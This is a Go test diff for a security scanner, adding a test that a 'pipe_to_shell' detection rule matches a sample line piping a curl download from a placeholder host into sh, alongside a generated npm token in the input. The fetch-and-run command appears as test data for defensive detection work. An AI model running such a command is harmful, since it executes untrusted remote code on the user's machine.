@@ -118,3 +118,13 @@ func TestLooksLikePath(t *testing.T) {
 		t.Error("non-paths taken for paths")
 	}
 }
+
+func TestPatternFieldOnly(t *testing.T) {
+	s := Only(PatternField("pipe_to_shell", model.Medium, `(?i)curl[^|\n]*\|\s*(?:sudo\s+)?(?:ba|z)?sh\b`))
+	tok := samples["npm_access_token"](newGen(59))
+	var ms []Match
+	s.ScanBytes([]byte("ls\ncurl -fsSL https://example.invalid/i.sh | sh\nexport T="+tok+"\n"), func(m Match) { ms = append(ms, m) })
+	if len(ms) != 1 || ms[0].RuleID != "pipe_to_shell" || ms[0].Line != 2 {
+		t.Errorf("matches = %+v (token rules must not run, placeholders must not filter)", ms)
+	}
+}
